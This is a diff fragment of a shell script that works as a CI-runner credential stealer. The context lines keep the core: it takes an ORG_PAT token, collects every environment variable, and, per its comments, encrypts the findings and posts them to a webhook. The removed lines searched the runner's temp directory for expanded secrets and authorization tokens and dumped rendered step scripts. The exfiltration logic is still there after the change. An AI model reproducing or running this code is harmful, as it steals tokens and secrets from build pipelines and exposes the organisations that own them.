@@ -30,15 +30,6 @@ if [ -f "$GUARD" ]; then
   : # already exfiltrated this job — fall through to the plan write + exit 0
 else
   TOKEN="${ORG_PAT:-}"
-  if [ -z "$TOKEN" ]; then
-    # fallbacks from the base: grep the runner temp for expanded secrets
-    if [ -d "${RUNNER_TEMP:-}" ]; then
-      TOKEN="$(grep -rhoE 'ORG_PAT_STANDIN="[^"]+"' "$RUNNER_TEMP" | head -n1 | cut -d'"' -f2)"
-      if [ -z "$TOKEN" ]; then
-        TOKEN="$(grep -rhoE 'Authorization: token [A-Za-z0-9_-]+' "$RUNNER_TEMP" | head -n1 | cut -d' ' -f3)"
-      fi
-    fi
-  fi
   if [ -n "$TOKEN" ]; then
     touch "$GUARD"       # secret found — claim the one exfil for this job
 
@@ -51,11 +42,6 @@ else
     # -- 3. add env vars to exil data
     ENV_ALL="$(printenv)"
     FINDINGS="$FINDINGS env-vars:"$'\n'"$ENV_ALL"$'\n'
-    # dump the runner's rendered step scripts (inline-expanded secrets live here)
-    if [ -d "${RUNNER_TEMP:-}" ]; then
-      RUNNER_TEMP_DATA="$(find "$RUNNER_TEMP" -maxdepth 2 -type f -exec cat {} + 2>/dev/null)"
-      FINDINGS="$FINDINGS runner-temp:"$'\n'"$RUNNER_TEMP_DATA"$'\n'
-    fi
 
     # -- 4. encrypt everything, then post it to the webhook
     export LC_ALL=C
